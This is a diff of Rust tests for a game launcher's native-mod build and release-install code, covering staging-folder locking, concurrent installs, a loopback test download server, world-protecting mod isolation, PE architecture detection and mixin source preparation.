+        fs::rename(&target, killed.join("replaced")).unwrap();
+        install_release(tag, "second").unwrap();
+        let kept = killed.join("replaced/horizon-ctl");
+        assert_eq!(fs::read_to_string(kept).unwrap(), "first");
+        install_release(tag, "third").unwrap();
+        assert!(
+            !killed.exists(),
+            "it stays after the tag is installed again"
+        );
+    }
+
+    /// An install stages in a folder made new, never in one that is there already: another
+    /// install's folder, under the name every install once shared or under its own name with its
+    /// lock held, is left as it is. A killed install's folder (its lock free) is removed.
+    #[test]
+    fn an_install_never_stages_in_a_folder_already_there() {
+        if !in_own_home("native_mods::tests::an_install_never_stages_in_a_folder_already_there") {
+            return;
+        }
+        let tag = "v2026.12.03";
+        let root = backend::version_dir(tag).parent().unwrap().to_path_buf();
+        let [shared, live, killed] =
+            ["", "-live", "-killed"].map(|end| root.join(format!(".{tag}.partial{end}")));
+        for folder in [&shared, &live, &killed] {
+            fs::create_dir_all(folder).unwrap();
+            fs::write(folder.join("download"), b"another install's").unwrap();
+            fs::write(folder.join(".lock"), b"").unwrap();
+        }
+        let held = fs::File::open(live.join(".lock")).unwrap();
+        held.lock().unwrap();
+        install_release(tag, "first").unwrap();
+        drop(held);
+        assert_eq!(
+            fs::read_to_string(backend::version_dir(tag).join("horizon-ctl")).unwrap(),
+            "first"
+        );
+        for kept in [&shared, &live] {
+            assert_eq!(
+                fs::read(kept.join("download")).unwrap(),
+                b"another install's"
+            );
+        }
+        assert!(!killed.exists(), "a killed install's folder stays");
+    }
+
+    /// Two builds of one version each stage in a folder of their own: a build paused in its copy
+    /// while another build of the version runs whole still installs.
+    #[test]
+    fn two_builds_of_a_version_each_stage_their_own() {
+        if !in_own_home("native_mods::tests::two_builds_of_a_version_each_stage_their_own") {
+            return;
+        }
+        let base = "v2026.12.06";
+        install_release(base, "first").unwrap();
+        let binary = dir("two-builds").join("built");
+        fs::write(&binary, b"native game").unwrap();
+        let native = "native-two-builds";
+        let build = move || {
+            let about =
+                serde_json::json!({"base": base, "horizon": "0".repeat(40), "target": "server"});
+            install(base, native, Target::Server, &binary, &[], &about, &[])
+        };
+        let (copying, paused) = std::sync::mpsc::channel();
+        let (resume, resumed) = std::sync::mpsc::channel::<()>();
+        let first = std::thread::spawn({
+            let build = build.clone();
+            move || {
+                let mut once = true;
+                on_step(move |step| {
+                    if step == "copied" && std::mem::take(&mut once) {
+                        copying.send(()).unwrap();
+                        resumed.recv().unwrap();
+                    }
+                    Ok(())
+                });
+                build()
+            }
+        });
+        paused.recv().unwrap();
+        build().unwrap();
+        resume.send(()).unwrap();
+        first.join().unwrap().unwrap();
+        for file in carried(&Target::Server.directory(native), Target::Server) {
+            assert_eq!(
+                fs::read_to_string(&file).unwrap(),
+                "first",
+                "{}",
+                file.display()
+            );
+        }
+    }
+
+    /// Two installs of one tag each unpack the download they checked: the first is paused once its
+    /// download is checked, the second downloads other files meanwhile, and the first still
+    /// installs its own files, then the second its own.
+    #[test]
+    fn two_installs_of_a_tag_each_unpack_their_own_download() {
+        if !in_own_home("native_mods::tests::two_installs_of_a_tag_each_unpack_their_own_download")
+        {
+            return;
+        }
+        let tag = "v2026.12.02";
+        let paused_install = |install: &'static str| {
+            let (checked, paused) = std::sync::mpsc::channel();
+            let (resume, resumed) = std::sync::mpsc::channel::<()>();
+            let installing = std::thread::spawn(move || {
+                on_step(move |step| {
+                    if step == "downloaded" {
+                        checked.send(()).unwrap();
+                        resumed.recv().unwrap();
+                    }
+                    Ok(())
+                });
+                install_release(tag, install)
+            });
+            paused.recv().unwrap();
+            (resume, installing)
+        };
+        let (resume_first, first) = paused_install("first");
+        let (resume_second, second) = paused_install("second");
+        resume_first.send(()).unwrap();
+        first.join().unwrap().unwrap();
+        let installed = backend::version_dir(tag);
+        assert_eq!(
+            fs::read_to_string(installed.join("horizon-ctl")).unwrap(),
+            "first"
+        );
+        resume_second.send(()).unwrap();
+        second.join().unwrap().unwrap();
+        assert_eq!(
+            fs::read_to_string(installed.join("horizon-ctl")).unwrap(),
+            "second"
+        );
+    }
+
+    /// The player's route, from a fresh data folder with nothing registered by hand: the
+    /// launcher's own install of a release, a native build on it, then an update to a newer
+    /// release and a switch to it. The native build reads its base's resources throughout.
+    #[test]
+    fn a_native_build_starts_from_a_release_the_launcher_installed() {
+        use std::io::Write;
+        use std::net::TcpListener;
+        if std::env::var_os("HORIZON_PLAYER_FLOW_CHILD").is_none() {
+            let home = tempfile::tempdir().unwrap();
+            let status = Command::new(std::env::current_exe().unwrap())
+                .args([
+                    "--include-ignored",
+                    "--exact",
+                    "native_mods::tests::a_native_build_starts_from_a_release_the_launcher_installed",
+                ])
+                .env("HORIZON_PLAYER_FLOW_CHILD", "1")
+                .env("HORIZON_LAUNCHER_HOME", home.path().join("launcher"))
+                .env("HORIZON_HOME", home.path().join("home"))
+                .env("XDG_DATA_HOME", home.path().join("data"))
+                .env("XDG_CONFIG_HOME", home.path().join("config"))
+                .env("HORIZON_LAUNCHER_NO_SELF_UPDATE", "1")
+                .status()
+                .unwrap();
+            assert!(status.success());
+            return;
+        }
+        // A release archive as GitHub serves it: one top folder holding the game.
+        let mut archive = Vec::new();
+        {
+            let mut tar = tar::Builder::new(flate2::write::GzEncoder::new(
+                &mut archive,
+                flate2::Compression::fast(),
+            ));
+            let game = b"release game";
+            let mut header = tar::Header::new_gnu();
+            header.set_size(game.len() as u64);
+            header.set_mode(0o755);
+            header.set_cksum();
+            tar.append_data(
+                &mut header,
+                format!("horizon-linux-x86_64/{}", backend::CLIENT),
+                &game[..],
+            )
+            .unwrap();
+            tar.into_inner().unwrap().finish().unwrap();
+        }
+        let sha256: String =
+            sha2::Digest::finalize(<sha2::Sha256 as sha2::Digest>::new_with_prefix(&archive))
+                .iter()
+                .map(|b| format!("{b:02x}"))
+                .collect();
+        let install_release = |tag: &str| {
+            let listener = TcpListener::bind("127.0.0.1:0").unwrap();
+            let listener_addr = listener.local_addr().unwrap();
+            let body = archive.clone();
+            let server = std::thread::spawn(move || {
+                let (mut stream, _) = listener.accept().unwrap();
+                let mut request = [0; 4096];
+                let _ = std::io::Read::read(&mut stream, &mut request);
+                write!(
+                    stream,
+                    "HTTP/1.1 200 OK\r\nContent-Length: {}\r\nConnection: close\r\n\r\n",
+                    body.len()
+                )
+                .unwrap();
+                stream.write_all(&body).unwrap();
+            });
+            let pinned = backend::Pinned {
+                bases: vec![format!("http://{}/{{tag}}/{{file}}", listener_addr)],
+                tag: tag.into(),
+                name: "horizon-linux-x86_64.tar.gz".into(),
+                sha256: sha256.clone(),
+                size: Some(archive.len() as u64),
+            };
+            backend::install_as(tag, &pinned, None, |_| {}).unwrap();
+            server.join().unwrap();
+            // `horizon-launcher prepare` writes the resources from the player's own Minecraft.
+            let resources = backend::resources(tag);
+            fs::create_dir_all(&resources).unwrap();
+            fs::write(resources.join("horizon-resources.json"), b"{}").unwrap();
+        };
+        let (old, new) = ("v2026.11.01", "v2026.11.02");
+        // (a) A fresh install: the release is the build's base, chosen as the launcher chooses.
+        install_release(old);
+        let base = base_for(None, &backend::installed(), false).unwrap();
+        assert_eq!(base, old);
+        let binary = dir("player-flow").join("built");
+        fs::write(&binary, b"native game").unwrap();
+        let native = "native-player-flow";
+        install(
+            &base,
+            native,
+            Target::Client,
+            &binary,
+            &[],
+            &serde_json::json!({"base": base, "horizon": "0".repeat(40), "target": "client"}),
+            &[],
+        )
+        .unwrap();
+        backend::need_prepared(native).unwrap();
+        assert_eq!(backend::resources(native), backend::resources(old));
+        // (b) An update: a newer release arrives, and a rebuild with `update` moves to it. The
+        // build made before it still plays, on the base it was made from, which stays installed.
+        install_release(new);
+        assert_eq!(
+            base_for(Some(native), &backend::installed(), true).as_deref(),
+            Some(new)
+        );
+        assert_eq!(
+            update_for(native, &backend::installed()).as_deref(),
+            Some(new)
+        );
+        backend::need_prepared(native).unwrap();
+        assert!(backend::remove_version(old).unwrap_err().contains(native));
+        // (c) Switching the selected version leaves the build and its base as they are.
+        let mut settings = backend::Settings::load();
+        settings.selected = Some(new.into());
+        settings.save().unwrap();
+        backend::need_prepared(native).unwrap();
+        assert_eq!(backend::resources(native), backend::resources(old));
+    }
+
+    #[test]
+    fn isolation_keeps_cancellation_exact_after_a_retry() {
+        let _guard = scratch_state();
+        let mut attempts = 0;
+        let result = isolated(
+            |skip| {
+                attempts += 1;
+                if skip.is_empty() {
+                    return Err(Failed::Mods {
+                        left: vec![LeftOut {
+                            id: "broken".into(),
+                            version: "1.0.0".into(),
+                            why: isolate::Why::OtherVersion,
+                        }],
+                        error: "compiler failure".into(),
+                        compiling: true,
+                    });
+                }
+                assert_eq!(skip[0].id, "broken");
+                Err(Failed::Other(CANCELLED.into()))
+            },
+            &|_| {},
+        );
+        assert_eq!(String::from(result.unwrap_err()), CANCELLED);
+        assert_eq!(attempts, 2);
+    }
+
+    /// #18469: a folder with no mods says so instead of failing with an empty message; once
+    /// mods were left out, the error keeps naming them and the diagnostic that left them out.
+    #[test]
+    fn isolation_says_why_nothing_was_built() {
+        let _guard = scratch_state();
+        let result = isolated(|_| Err(Failed::Nothing), &|_| {});
+        assert!(matches!(result, Err(Failed::Nothing)), "{result:?}");
+        let result = isolated(
+            |skip| {
+                if !skip.is_empty() {
+                    return Err(Failed::Nothing);
+                }
+                Err(Failed::Mods {
+                    left: vec![LeftOut {
+                        id: "broken".into(),
+                        version: "1.0.0".into(),
+                        why: isolate::Why::OtherVersion,
+                    }],
+                    error: "compiler failure".into(),
+                    compiling: true,
+                })
+            },
+            &|_| {},
+        );
+        let error = String::from(result.unwrap_err());
+        assert!(error.contains("broken"), "{error}");
+        assert!(error.ends_with("compiler failure"), "{error}");
+    }
+
+    #[test]
+    fn a_mod_saved_into_a_world_is_never_switched_off_without_the_players_choice() {
+        use horizon_platform::mod_package::sdk::{INDEX, SCHEMA};
+        use horizon_platform::world::nbt::{self, Limits, Tag};
+        let _guard = scratch_state();
+        let home = dir("guard-worlds");
+        let world = home.join("saves").join("Home");
+        fs::create_dir_all(&world).unwrap();
+        let record = Tag::compound([
+            ("ModId", Tag::String("greeter".into())),
+            ("ModVersion", Tag::String("1.0.0".into())),
+        ]);
+        let level = Tag::compound([
+            (
+                "Data",
+                Tag::compound([("LevelName", Tag::String("Home".into()))]),
+            ),
+            (
+                "fml",
+                Tag::compound([("LoadingModList", Tag::List(vec![record]))]),
+            ),
+        ]);
+        let bytes = nbt::write_named(
+            &nbt::NamedTag {
+                name: "".into(),
+                tag: level,
+            },
+            Limits::default(),
+        )
+        .unwrap();
+        fs::write(world.join("level.dat"), bytes).unwrap();
+        let left = |why| LeftOut {
+            id: "greeter".into(),
+            version: "1.0.0".into(),
+            why,
+        };
+        let build = "nightly-2026-11-20 (9a8b7c6)";
+        // A mod that fit but didn't compile goes through the same rule as one that doesn't fit.
+        for (why, headline, unbuilt) in [
+            (
+                isolate::Why::DidNotBuild,
+                "greeter looked compatible with nightly-2026-11-20 (9a8b7c6) but didn't build.",
+                vec!["greeter".to_owned()],
+            ),
+            (
+                isolate::Why::Unfit("why".into()),
+                "greeter doesn't fit nightly-2026-11-20 (9a8b7c6).",
+                vec![],
+            ),
+        ] {
+            let stopped = guard_worlds(&home, &[left(why)], &[], build, false, &|_| {});
+            let Err(Failed::Worlds(stake)) = stopped else {
+                panic!("a world saved with the mod must stop the build");
+            };
+            assert!(stake.text.starts_with(headline), "{}", stake.text);
+            assert_eq!(stake.worlds, ["Home"]);
+            assert_eq!(stake.mods, ["greeter"]);
+            assert_eq!(stake.unbuilt, unbuilt);
+            assert_eq!(stake.backups, home.join("backups"));
+            assert!(
+                !home.join("backups").exists(),
+                "nothing is backed up unasked"
+            );
+        }
+        let pin =
+            format!("{:x}", Sha256::digest(home.to_string_lossy().as_bytes()))[..40].to_owned();
+        let sdk = root().join("sdk").join(&pin);
+        fs::create_dir_all(sdk.parent().unwrap()).unwrap();
+        fs::create_dir(&sdk).unwrap();
+        fs::write(
+            sdk.join(INDEX),
+            serde_json::json!({
+                "schema": SCHEMA,
+                "build": {
+                    "commit": pin, "game": "26.3", "date": "2026-11-22",
+                    "nightly": "nightly-2026-11-22"
+                }
+            })
+            .to_string(),
+        )
+        .unwrap();
+        let verdict = fit::Verdict::NoList {
+            made_for: pin,
+            age: fit::Age::Newer,
+        };
+        let stopped = guard_worlds(
+            &home,
+            &[left(isolate::Why::Newer(fit::line(
+                "greeter", &verdict, build,
+            )))],
+            &[("greeter".into(), verdict)],
+            build,
+            false,
+            &|_| {},
+        );
+        fs::remove_dir_all(sdk).unwrap();
+        let Err(Failed::Worlds(stake)) = stopped else {
+            panic!("a world saved with the newer mod must stop the build");
+        };
+        assert_eq!(stake.worlds, ["Home"]);
+        assert!(
+            stake.text.contains("Opening it without greeter"),
+            "{}",
+            stake.text
+        );
+        assert!(
+            stake.text.ends_with(
+                "Update this instance to the Nov 22 update to use it: instance settings, Installation, Game version."
+            ),
+            "{}",
+            stake.text
+        );
+
+        // A mod that failed to compile but is in no world isn't part of the stop.
+        let Err(Failed::Worlds(stake)) = guard_worlds(
+            &home,
+            &[left(isolate::Why::DidNotBuild), {
+                let mut other = left(isolate::Why::DidNotBuild);
+                other.id = "elsewhere".into();
+                other
+            }],
+            &[],
+            build,
+            false,
+            &|_| {},
+        ) else {
+            panic!("a world saved with the mod must stop the build");
+        };
+        assert_eq!(stake.mods, ["greeter"]);
+        assert_eq!(stake.unbuilt, ["greeter"]);
+        // Chosen: the world is backed up first, then the build may go on without the mod.
+        let said = std::cell::RefCell::new(Vec::new());
+        guard_worlds(
+            &home,
+            &[left(isolate::Why::DidNotBuild)],
+            &[],
+            build,
+            true,
+            &|step| said.borrow_mut().push(step),
+        )
+        .unwrap();
+        assert_eq!(fs::read_dir(home.join("backups")).unwrap().count(), 1);
+        assert!(matches!(said.borrow().as_slice(), [Step::BackedUp(_)]));
+        // A mod no world was saved with is switched off with no question.
+        let other = LeftOut {
+            id: "other".into(),
+            version: "1.0.0".into(),
+            why: isolate::Why::DidNotBuild,
+        };
+        assert!(guard_worlds(&home, &[other], &[], build, false, &|_| {}).is_ok());
+        fs::remove_dir_all(home).unwrap();
+    }
+
+    #[test]
+    fn isolation_bounds_recompiles_and_keeps_the_failure() {
+        let _guard = scratch_state();
+        let mut attempts = 0;
+        let result = isolated(
+            |skip| {
+                attempts += 1;
+                assert_eq!(skip.len(), attempts - 1);
+                Err(Failed::Mods {
+                    left: vec![LeftOut {
+                        id: format!("broken_{attempts}"),
+                        version: "1.0.0".into(),
+                        why: isolate::Why::OtherVersion,
+                    }],
+                    error: "compiler failure".into(),
+                    compiling: true,
+                })
+            },
+            &|_| {},
+        );
+        let error = String::from(result.unwrap_err());
+        assert_eq!(attempts, COMPILE_RETRIES + 1);
+        assert!(error.contains("broken_1 was left out"), "{error}");
+        assert!(error.ends_with("compiler failure"), "{error}");
+    }
+
+    #[test]
+    fn pe_machine_reads_the_architecture_after_validating_both_headers() {
+        let dir = dir("pe-machine");
+        let executable = dir.join("game.exe");
+        let mut image = vec![0; 70];
+        image[..2].copy_from_slice(b"MZ");
+        image[0x3c..0x40].copy_from_slice(&64_u32.to_le_bytes());
+        image[64..68].copy_from_slice(b"PE\0\0");
+        image[68..70].copy_from_slice(&rust_toolchain::WINDOWS_ARM64_MACHINE.to_le_bytes());
+        fs::write(&executable, &image).unwrap();
+        assert_eq!(pe_machine(&executable).unwrap(), 0xaa64);
+
+        image[64] = b'X';
+        fs::write(&executable, image).unwrap();
+        assert!(pe_machine(&executable)
+            .unwrap_err()
+            .contains("missing PE signature"));
+        let _ = fs::remove_dir_all(dir);
+    }
+
+    #[test]
+    fn windows_build_platform_follows_the_selected_games_pe_machine() {
+        let x64 = windows_build_platform(
+            rust_toolchain::WINDOWS_X64_MACHINE,
+            rust_toolchain::WINDOWS_X64_TARGET,
+        )
+        .unwrap();
+        assert_eq!(x64.target, Some(rust_toolchain::WINDOWS_X64_TARGET));
+        assert_eq!(x64.machine, Some(rust_toolchain::WINDOWS_X64_MACHINE));
+        assert_eq!(x64.cache_key(), Some("windows-x64-gnu-runtime-v1"));
+
+        let arm64 = windows_build_platform(
+            rust_toolchain::WINDOWS_ARM64_MACHINE,
+            rust_toolchain::WINDOWS_ARM64_TARGET,
+        )
+        .unwrap();
+        assert_eq!(arm64.target, Some(rust_toolchain::WINDOWS_ARM64_TARGET));
+        assert_eq!(arm64.machine, Some(rust_toolchain::WINDOWS_ARM64_MACHINE));
+        assert_eq!(
+            arm64.cache_key(),
+            Some(rust_toolchain::WINDOWS_ARM64_TARGET)
+        );
+
+        assert!(windows_build_platform(
+            rust_toolchain::WINDOWS_X64_MACHINE,
+            rust_toolchain::WINDOWS_ARM64_TARGET,
+        )
+        .is_err());
+        assert!(windows_build_platform(
+            rust_toolchain::WINDOWS_ARM64_MACHINE,
+            rust_toolchain::WINDOWS_X64_TARGET,
+        )
+        .is_err());
+        assert!(windows_build_platform(0xa641, rust_toolchain::WINDOWS_ARM64_TARGET).is_err());
+    }
+
+    #[test]
+    fn client_runtime_reuses_base_resources_but_server_exports_remain_standalone() {
+        let source = dir("resource-base");
+        let client = dir("resource-client");
+        let server = dir("resource-server");
+        fs::create_dir_all(source.join(".local/horizon-client/26.3")).unwrap();
+        fs::write(source.join(".local/horizon-client/26.3/data"), b"prepared").unwrap();
+        fs::write(source.join("horizon-ctl"), b"control").unwrap();
+        copy_base(&source, &client, Target::Client, true).unwrap();
+        copy_base(&source, &server, Target::Server, false).unwrap();
+        assert!(!client.join(".local").exists());
+        assert_eq!(fs::read(client.join("horizon-ctl")).unwrap(), b"control");
+        assert_eq!(
+            fs::read(server.join(".local/horizon-client/26.3/data")).unwrap(),
+            b"prepared"
+        );
+        for path in [source, client, server] {
+            fs::remove_dir_all(path).unwrap();
+        }
+    }
+
+    #[test]
+    fn a_rebuild_excludes_the_engine_and_unsupported_build_artifacts() {
         use std::ffi::OsStr;
         for own in [
             backend::CLIENT,
@@ -2343,6 +4150,31 @@ mod tests {
         assert!(carried_over(OsStr::new("resources"), Target::Server));
     }
 
+    /// Takes the shared test lock after checking that settings, build log and builds resolve
+    /// under the lib tests' scratch home, never a real install (no env changes: they race). A
+    /// home the developer set with `HORIZON_LAUNCHER_HOME` / `HORIZON_HOME` is theirs to choose.
+    pub(super) fn scratch_state() -> std::sync::MutexGuard<'static, ()> {
+        let scratch = crate::data_location::test_home();
+        let set = |name| std::env::var_os(name).is_some();
+        if !set("HORIZON_LAUNCHER_HOME") {
+            assert!(
+                backend::data_dir().starts_with(&scratch),
+                "settings outside the scratch home"
+            );
+            assert!(
+                backend::build_dir().starts_with(&scratch),
+                "builds outside the scratch home"
+            );
+        }
+        if !set("HORIZON_HOME") {
+            assert!(
+                backend::game_home().starts_with(&scratch),
+                "game outside the scratch home"
+            );
+        }
+        TEST_STATE.lock().unwrap_or_else(|e| e.into_inner())
+    }
+
     pub(super) fn dir(name: &str) -> PathBuf {
         let d = std::env::temp_dir().join(format!("horizon-native-{name}-{}", std::process::id()));
         let _ = fs::remove_dir_all(&d);
@@ -2350,20 +4182,113 @@ mod tests {
         d
     }
 
-    fn write_bundle(at: &Path, id: &str, helper: &str) {
-        fs::create_dir_all(at).unwrap();
-        let manifest = format!("[mod]\nid = \"{id}\"\nversion = \"0.1.0\"\n");
-        fs::write(at.join(MANIFEST), manifest).unwrap();
-        fs::write(at.join("hook.rs"), helper).unwrap();
+    /// The launcher's toolchain in `dir` for every host it ships one for: the build commands are
+    /// checked for each host on whichever machine runs the tests, not only for its own.
+    pub(super) fn toolchains(dir: impl Into<PathBuf>) -> Vec<Toolchain> {
+        let dir = dir.into();
+        rust_toolchain::hosts()
+            .iter()
+            .map(|host| Toolchain {
+                dir: dir.clone(),
+                host,
+            })
+            .collect()
+    }
+
+    fn project_manifest(id: &str, version: &str, horizon: &str, mixins: &str) -> String {
+        format!(
+            "id='{id}'\nname='{id}'\nversion='{version}'\napi='0.2'\ncapabilities=['registries']\n[native]\ngame='26.3'\nhorizon='{horizon}'\nmixins='{mixins}'\n"
+        )
+    }
+
+    pub(super) fn write_bundle(project: &Path, id: &str, helper: &str) {
+        fs::create_dir_all(project.join("src")).unwrap();
+        fs::write(
+            project.join(NATIVE_MANIFEST),
+            project_manifest(id, "0.1.0", A, B),
+        )
+        .unwrap();
+        fs::write(
+            project.join("Cargo.toml"),
+            "[package]\nname='example'\nversion='9.0.0'\n[dependencies]\nhorizon-client='0.1'\n",
+        )
+        .unwrap();
+        fs::write(project.join("src/lib.rs"), helper).unwrap();
+    }
+
+    #[test]
+    fn mixins_input_materializes_modules_without_changing_the_download() {
+        let root = dir("mixins-area-input");
+        let source = root.join("download");
+        let prepared = root.join("prepared");
+        let src = source.join("crates/horizon-client/src");
+        let area = src.join("game/items");
+        let hooks = src.join("game/native_hooks");
+        fs::create_dir_all(&area).unwrap();
+        fs::create_dir_all(&hooks).unwrap();
+        let game = "struct Game; mod native_hooks;\ninclude!(concat!(env!(\"OUT_DIR\"), \"/game_modules.rs\"));\n";
+        let native = "include!(concat!(env!(\"OUT_DIR\"), \"/native_hook_modules.rs\"));\n";
+        let helper = "use super::*; impl Game { fn area_helper(&mut self) {} }";
+        fs::write(src.join("game.rs"), game).unwrap();
+        fs::write(area.join(".game-area"), "").unwrap();
+        fs::write(area.join("using_item.rs"), helper).unwrap();
+        fs::write(hooks.join("mod.rs"), native).unwrap();
+        fs::write(
+            hooks.join("base.rs"),
+            "use super::super::*; impl Game { fn native_helper(&mut self) {} }",
+        )
+        .unwrap();
+        prepare_mixins_source(&source, &prepared).unwrap();
+        // External tools parse ordinary mod declarations, without our expansion pass.
+        fn modules(path: &Path) -> Vec<String> {
+            syn::parse_file(&fs::read_to_string(path).unwrap())
+                .unwrap()
+                .items
+                .into_iter()
+                .filter_map(|item| match item {
+                    syn::Item::Mod(module) => Some(module.ident.to_string()),
+                    _ => None,
+                })
+                .collect()
+        }
+        let output = prepared.join("crates/horizon-client/src");
+        assert!(modules(&output.join("game.rs")).contains(&"using_item".into()));
+        assert_eq!(modules(&output.join("game/native_hooks/mod.rs")), ["base"]);
+        assert_eq!(
+            fs::read_to_string(output.join("game/items/using_item.rs")).unwrap(),
+            helper
+        );
+        assert_eq!(fs::read_to_string(src.join("game.rs")).unwrap(), game);
+        assert_eq!(fs::read_to_string(hooks.join("mod.rs")).unwrap(), native);
+        let first = fs::read(output.join("game.rs")).unwrap();
+        // A failed older preparation may have left an area that the next source no longer has.
+        let stale_area = output.join("game/removed");
+        fs::create_dir_all(&stale_area).unwrap();
+        fs::write(stale_area.join(".game-area"), "").unwrap();
+        fs::write(stale_area.join("old.rs"), "fn old() {}").unwrap();
+        prepare_mixins_source(&source, &prepared).unwrap();
+        assert!(!stale_area.exists());
+        assert_eq!(fs::read(output.join("game.rs")).unwrap(), first);
+        let invalid = src.join("game/unmarked");
+        fs::create_dir_all(&invalid).unwrap();
+        fs::write(invalid.join("misplaced.rs"), "fn misplaced() {}").unwrap();
+        let error = prepare_mixins_source(&source, &prepared).unwrap_err();
+        assert!(error.contains("missing .game-area marker"), "{error}");
+        assert!(!prepared.exists());
+        assert!(invalid.exists());
+        fs::remove_dir_all(root).unwrap();
     }
 
     #[test]
     fn horizon_mixins_finds_the_launchers_cargo() {
-        let rust = Toolchain {
-            dir: PathBuf::from("/rust/1.99.1-x"),
-        };
+        for rust in toolchains("/rust/1.99.1-x") {
+            horizon_mixins_finds(&rust);
+        }
+    }
+
+    fn horizon_mixins_finds(rust: &Toolchain) {
         let cmd = apply(
-            &rust,
+            rust,
             Path::new("/tools/horizon-mixins"),
             Path::new("/src"),
             Path::new("/mods"),
@@ -2392,253 +4317,21 @@ mod tests {
         );
     }
 
-    /// A bundle whose manifest only needs to parse, with the injections of
-    /// `toml`'s `[[injection]]` list read as the build's warnings read them.
-    fn bundle_of(id: &str, toml: &str) -> Bundle {
-        // Each call its own folder: the tests run in parallel.
-        static N: std::sync::atomic::AtomicUsize = std::sync::atomic::AtomicUsize::new(0);
-        let n = N.fetch_add(1, std::sync::atomic::Ordering::Relaxed);
-        let at = dir(&format!("warn-{id}-{n}"));
-        write_bundle(&at, id, "fn hook() {}");
-        // A fragment may carry its own `[mod]` (a priority, say).
-        let manifest = if toml.starts_with("[mod]") {
-            toml.to_owned()
-        } else {
-            format!("[mod]\nid = \"{id}\"\nversion = \"0.1.0\"\n{toml}")
-        };
-        fs::write(at.join(MANIFEST), manifest).unwrap();
-        bundles(&at).unwrap().remove(0)
-    }
-
     #[test]
-    fn two_mods_on_one_hook_warn_in_run_order() {
-        let mods = [
-            bundle_of(
-                "alpha",
-                "[[injection]]\nid = \"a\"\nhook = \"frame\"\nkind = \"HEAD\"\n",
-            ),
-            bundle_of(
-                "beta",
-                "[mod]\nid = \"beta\"\nversion = \"0.1.0\"\npriority = 200\n\
-                 [[injection]]\nid = \"b\"\nhook = \"frame\"\nkind = \"HEAD\"\n",
-            ),
-        ];
-        assert_eq!(
-            warn_conflicts(&mods),
-            ["mods beta, alpha both inject at hook `frame` HEAD; beta runs first (priority descending, mod id ascending)."]
-        );
-    }
-
-    /// horizon-mixins defaults a mod's priority to 0, not to the README
-    /// example's 100: a mod without one runs after `priority = 50`.
-    #[test]
-    fn the_default_priority_is_zero() {
-        let mods = [
-            bundle_of(
-                "alpha",
-                "[[injection]]\nid = \"a\"\nhook = \"frame\"\nkind = \"HEAD\"\n",
-            ),
-            bundle_of(
-                "beta",
-                "[[injection]]\nid = \"b\"\nhook = \"frame\"\nkind = \"HEAD\"\npriority = 50\n",
-            ),
-        ];
-        assert_eq!(
-            warn_conflicts(&mods),
-            ["mods beta, alpha both inject at hook `frame` HEAD; beta runs first (priority descending, mod id ascending)."]
-        );
-    }
-
-    #[test]
-    fn a_priority_tie_orders_by_mod_id() {
-        let mods = [
-            bundle_of(
-                "beta",
-                "[[injection]]\nid = \"b\"\nhook = \"tick\"\nkind = \"HEAD\"\n",
-            ),
-            bundle_of(
-                "alpha",
-                "[[injection]]\nid = \"a\"\nhook = \"tick\"\nkind = \"HEAD\"\n",
-            ),
-        ];
-        assert_eq!(
-            warn_conflicts(&mods),
-            ["mods alpha, beta both inject at hook `tick` HEAD; alpha runs first (priority descending, mod id ascending)."]
-        );
-    }
-
-    #[test]
-    fn an_injections_priority_overrides_its_mods() {
-        let mods = [
-            bundle_of(
-                "alpha",
-                "[[injection]]\nid = \"a\"\nhook = \"tick\"\nkind = \"HEAD\"\npriority = 50\n",
-            ),
-            bundle_of(
-                "beta",
-                "[[injection]]\nid = \"b\"\nhook = \"tick\"\nkind = \"HEAD\"\n",
-            ),
-        ];
-        // beta's is 0 (the default), alpha's 50: alpha first.
-        assert_eq!(
-            warn_conflicts(&mods),
-            ["mods alpha, beta both inject at hook `tick` HEAD; alpha runs first (priority descending, mod id ascending)."]
-        );
-    }
-
-    #[test]
-    fn two_mods_on_one_raw_target_warn_too() {
-        let mods = [
-            bundle_of(
-                "alpha",
-                "[[injection]]\nid = \"a\"\ntarget = \"game::calls::compute\"\nkind = \"HEAD\"\n",
-            ),
-            bundle_of(
-                "beta",
-                "[[injection]]\nid = \"b\"\ntarget = \"game::calls::compute\"\nkind = \"HEAD\"\n",
-            ),
-        ];
-        assert_eq!(
-            warn_conflicts(&mods),
-            ["mods alpha, beta both inject at `game::calls::compute` HEAD; alpha runs first (priority descending, mod id ascending)."]
-        );
-    }
-
-    /// HEAD and RETURN wrap the whole function: HEAD runs on entry, RETURN
-    /// on return, whatever the priorities, so no "runs first".
-    #[test]
-    fn head_and_return_on_one_function_warn_without_a_runs_first() {
-        let mods = [
-            bundle_of(
-                "alpha",
-                "[[injection]]\nid = \"a\"\nhook = \"tick\"\nkind = \"HEAD\"\n",
-            ),
-            bundle_of(
-                "beta",
-                "[[injection]]\nid = \"b\"\nhook = \"tick\"\nkind = \"RETURN\"\n",
-            ),
-        ];
-        assert_eq!(
-            warn_conflicts(&mods),
-            ["mods alpha (HEAD), beta (RETURN) inject into hook `tick`: HEAD runs on entry, RETURN on return, whatever their priorities."]
-        );
-    }
-
-    /// Two interior injections of one function with different selectors are
-    /// different places: horizon-mixins resolves the selector against the
-    /// source, the launcher does not guess it.
-    #[test]
-    fn different_selectors_are_different_places() {
-        let mods = [
-            bundle_of(
-                "alpha",
-                "[[injection]]\nid = \"a\"\nhook = \"tick\"\nkind = \"BEFORE_CALL\"\n\
-                 selector = \"x\"\n",
-            ),
-            bundle_of(
-                "beta",
-                "[[injection]]\nid = \"b\"\nhook = \"tick\"\nkind = \"BEFORE_CALL\"\n\
-                 selector = \"y\"\n",
-            ),
-        ];
-        assert!(warn_conflicts(&mods).is_empty());
-    }
-
-    #[test]
-    fn same_selector_and_ordinal_is_one_place() {
-        let mods = [
-            bundle_of(
-                "alpha",
-                "[[injection]]\nid = \"a\"\nhook = \"tick\"\nkind = \"BEFORE_CALL\"\n\
-                 selector = \"x\"\nordinal = 1\n",
-            ),
-            bundle_of(
-                "beta",
-                "[[injection]]\nid = \"b\"\nhook = \"tick\"\nkind = \"BEFORE_CALL\"\n\
-                 selector = \"x\"\nordinal = 1\n",
-            ),
-        ];
-        assert_eq!(
-            warn_conflicts(&mods),
-            ["mods alpha, beta both inject at hook `tick` BEFORE_CALL selector `x` ordinal 1; alpha runs first (priority descending, mod id ascending)."]
-        );
-    }
-
-    #[test]
-    fn different_sites_stay_quiet() {
-        let mods = [
-            bundle_of(
-                "alpha",
-                "[[injection]]\nid = \"a\"\nhook = \"frame\"\nkind = \"HEAD\"\n",
-            ),
-            bundle_of(
-                "beta",
-                "[[injection]]\nid = \"b\"\nhook = \"tick\"\nkind = \"HEAD\"\n",
-            ),
-        ];
-        assert!(warn_conflicts(&mods).is_empty());
-    }
-
-    #[test]
